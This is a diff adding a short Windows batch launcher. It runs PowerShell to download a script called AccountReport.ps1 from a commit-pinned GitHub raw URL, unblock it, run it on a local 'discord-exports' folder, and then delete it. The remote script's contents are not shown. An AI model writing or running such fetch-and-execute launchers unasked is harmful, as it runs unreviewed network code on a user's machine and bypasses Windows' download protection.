@@ -1,0 +1,3 @@
+@echo off
+powershell.exe -NoProfile -ExecutionPolicy RemoteSigned -Command "$ErrorActionPreference = 'Stop'; $scriptPath = Join-Path $env:TEMP ('AccountReport-' + [guid]::NewGuid() + '.ps1'); try { Invoke-WebRequest -UseBasicParsing 'https://raw.githubusercontent.com/raincakecat/local-account-report/5af6ae3a8d19e4b8bc4088b8d9196b99bf5f76a7/AccountReport.ps1' -OutFile $scriptPath; Unblock-File -LiteralPath $scriptPath; & $scriptPath -DiscordExportDirectory (Join-Path (Get-Location).Path 'discord-exports') } finally { if (Test-Path -LiteralPath $scriptPath) { Remove-Item -LiteralPath $scriptPath } }"
+exit /b %ERRORLEVEL%
